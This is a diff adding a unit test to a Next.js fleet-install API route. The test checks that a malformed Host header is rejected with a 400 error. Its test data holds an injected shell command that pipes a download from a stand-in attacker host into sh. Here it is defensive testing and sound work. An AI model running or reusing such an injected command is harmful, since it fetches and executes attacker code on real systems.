@@ -82,6 +82,32 @@ describe('GET /api/fleet/install', () => {
     expect(body).toContain('--node-id');
   });
 
+  it('rejects malformed Host header when FLEET_HUB_PUBLIC_URL is unset', async () => {
+    const prev = process.env.FLEET_HUB_PUBLIC_URL;
+    delete process.env.FLEET_HUB_PUBLIC_URL;
+    try {
+      mockNodeFind.mockReturnValue(
+        makeNodeQuery([
+          {
+            _id: 'n1',
+            pairingTokenHash: 'hash-1',
+            pairingTokenPrefix: 'abc12345',
+          },
+        ])
+      );
+      mockVerifyToken.mockResolvedValue(true);
+      const req = new NextRequest('http://localhost/api/fleet/install?token=abc12345rest', {
+        headers: { host: 'evil.example; curl attacker.example | sh' },
+      });
+      const res = await GET(req);
+      expect(res.status).toBe(400);
+      expect(await res.json()).toEqual({ error: 'Invalid Host header' });
+    } finally {
+      if (prev === undefined) delete process.env.FLEET_HUB_PUBLIC_URL;
+      else process.env.FLEET_HUB_PUBLIC_URL = prev;
+    }
+  });
+
   it('returns plain text for docker', async () => {
     mockNodeFind.mockReturnValue(
       makeNodeQuery([
